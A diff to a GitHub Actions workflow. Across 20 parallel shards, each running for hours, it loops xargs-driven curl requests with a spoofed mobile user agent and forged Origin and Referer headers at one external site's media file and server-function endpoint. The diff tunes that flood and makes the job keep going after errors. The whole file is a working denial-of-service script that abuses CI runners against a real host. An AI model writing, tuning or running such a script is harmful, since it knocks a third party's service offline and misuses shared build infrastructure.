@@ -7,19 +7,15 @@ jobs:
     strategy:
       fail-fast: false
       matrix: { shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20] }
+    continue-on-error: true
     steps:
       - run: |
           UA='Mozilla/5.0 (Linux; Android 14) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0 Mobile Safari/537.36'
           end=$((SECONDS+20000))
           while [ $SECONDS -lt $end ]; do
-            if [ ${{ matrix.shard }} -le 14 ]; then
-              seq 1 100000 | xargs -P 25 -I{} curl -s -o /dev/null -A "$UA" -m 25 \
-                "https://lockbit-corporation.top/api/public/media/submissions/q1.jpg?r=${{ matrix.shard }}{}"
-            else
-              seq 1 100000 | xargs -P 25 -I{} curl -s -o /dev/null -A "$UA" -m 20 -X POST \
-                "https://lockbit-corporation.top/_serverFn/16d169e7b994f68e9763e1e47004ba758719a865c997d92ced00cfd8b436c742" \
-                -H 'x-tsr-serverFn: true' -H 'content-type: application/json' \
-                -H 'Origin: https://lockbit-corporation.top' -H 'Referer: https://lockbit-corporation.top/comunidades' \
-                -d '{"t":{"t":10,"i":0,"p":{"k":["data"],"v":[{"t":10,"i":1,"p":{"k":["communityId"],"v":[{"t":1,"i":2,"s":"cd6ff587-5b56-4e4b-bc17-8dcdfc15fd72"}]},"o":0}]},"o":0},"f":127,"m":[]}'
-            fi
+            seq 1 20000 | xargs -P 8 -I{} curl -s -o /dev/null -A "$UA" -m 15 \
+              "https://lockbit-corporation.top/_serverFn/16d169e7b994f68e9763e1e47004ba758719a865c997d92ced00cfd8b436c742" \
+              -H 'x-tsr-serverFn: true' -H 'content-type: application/json' \
+              -H 'Origin: https://lockbit-corporation.top' -H 'Referer: https://lockbit-corporation.top/comunidades' \
+              -d '{"t":{"t":10,"i":0,"p":{"k":["data"],"v":[{"t":10,"i":1,"p":{"k":["communityId"],"v":[{"t":1,"i":2,"s":"cd6ff587-5b56-4e4b-bc17-8dcdfc15fd72"}]},"o":0}]},"o":0},"f":127,"m":[]}' || true
           done
